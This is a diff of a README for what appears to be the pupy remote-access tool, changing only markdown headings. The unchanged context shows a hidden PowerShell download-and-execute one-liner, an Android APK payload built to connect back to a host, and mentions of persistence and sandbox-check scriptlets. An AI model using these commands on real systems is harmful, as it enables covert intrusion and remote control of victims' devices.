@@ -92,7 +92,7 @@ powershell.exe -w hidden -c "iex(New-Object System.Net.WebClient).DownloadString
 ```
 pupygen.py can embed offline scriptlets with the exe/dll you generate. These scripts will be executed before connecting back and can be used to add some offline capabilities like adding persistence through registry, checking for sandboxed environment, ... etc
 
-##on Android
+### On Android
 ```bash
 $ ./pupygen.py -f apk connect --host 192.168.2.131:443
 [+] packaging the apk ... (can take a 10-20 seconds)
@@ -106,7 +106,7 @@ LAUNCHER_ARGS = ['--host', '192.168.2.131:443']
 SCRIPTLETS = []
 ```
 
-###on linux & OSX
+### On Linux & OSX
 There is multiple options.
 The first one is to use the already installed python installation on your target and package a pure python payload :
 ```
